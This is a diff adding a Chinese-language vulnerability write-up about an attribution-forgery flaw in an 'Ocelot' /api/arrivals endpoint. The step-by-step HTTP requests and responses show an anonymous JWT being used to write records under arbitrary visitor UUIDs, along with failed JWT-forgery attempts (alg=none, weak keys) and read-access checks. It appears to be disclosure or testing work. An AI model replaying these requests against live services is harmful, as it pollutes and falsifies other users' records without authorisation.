@@ -1,0 +1,48 @@
+# Ocelot /api/arrivals 归属伪造（匿名 JWT）
+
+## 0. 前置
+- 前端站点匿名访问即下发 session.uuid = HS256 JWT，payload 只有 uuid + iat（无 exp、无租户）。
+- 请求体必须含 verticalType=VERTICAL_AUTO 与 sequence_number>0，否则 400/500。
+- 全程走正常 CDN/Cloudflare 路径，无需绕过 WAF。
+
+## 1. 取匿名身份
+GET https://<frontend-host>/ HTTP/1.1
+Host: <frontend-host>
+
+HTTP/1.1 200
+set-cookie: session.uuid=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1dWlkIjoiMDFhMWNiNmEtYmExOC03MWQ5LThkZjktZDRkMTU1OTNiOWI1IiwiaWF0IjoxNzk0NDE0MTMxfQ.<REDACTED>
+# payload = {"uuid":"<A-UUID>","iat":1794414131}；HS256，无 exp
+
+## 2. 正常写入（token A 写 arrival A）
+POST /api/arrivals HTTP/2
+Host: <ocelot-gateway-host>
+Content-Type: application/json
+
+{"arrival":{"uuid":"<A-UUID>","verticalType":"VERTICAL_AUTO","domain":"<frontend-host>","host":"attacker.example","ip":"1.1.1.1","sequence_number":1},"auth_token":"<A的JWT>","source":"marketplace-ui","visitor":{"domain":"<frontend-host>","uuid":"<A-UUID>"}}
+
+HTTP/2 200
+{"status":"200","arrival_id":"<arrival-id>","arrival":{"uuid":"<A-UUID>","visitor_uuid":"<A-UUID>","host":"attacker.example","ip":"1.1.1.1","traffic_tier":400}}
+# 客户端提交的 host / ip / domain 原样落库
+
+## 3. 归属伪造：visitor.uuid 与 token 无关
+POST /api/arrivals （同 §2，仅改 visitor.uuid）
+{"arrival":{"uuid":"<A-UUID>","verticalType":"VERTICAL_AUTO","domain":"<frontend-host>","host":"attacker.example","ip":"1.1.1.1","sequence_number":1},"auth_token":"<A的JWT>","source":"marketplace-ui","visitor":{"domain":"<frontend-host>","uuid":"11111111-1111-4111-8111-111111111111"}}
+
+HTTP/2 200
+{"status":"200",...,"arrival":{"uuid":"<A-UUID>","visitor_uuid":"11111111-1111-4111-8111-111111111111",...}}
+# visitor 归属未与 token 绑定 → 可写任意 visitor 名下（跨访客）
+
+## 4. 阴性对照（确认唯一绑定校验点是 arrival.uuid）
+POST /api/arrivals   # token 仍为 A，arrival.uuid 改成他人 <B-UUID>
+HTTP/2 400
+{"error":"Authentication token does not match arrival UUID","code":9}
+
+# 伪造 JWT（alg=none / 空密钥 / 弱密钥）
+HTTP/2 401
+{"error":"Cannot verify authentication token","code":16}
+
+## 5. 读取面（当前证否）
+GET  /api/sessions/<他人uuid>   Authorization/Cookie 用他人或自己的匿名 JWT → 403 Forbidden
+PUT  /api/sessions/<他人uuid>   → 403 Forbidden
+裸 uuid 当 cookie → 401
+# 结论：可写他人归属，但不可读他人数据（影响限于数据污染/归因伪造）
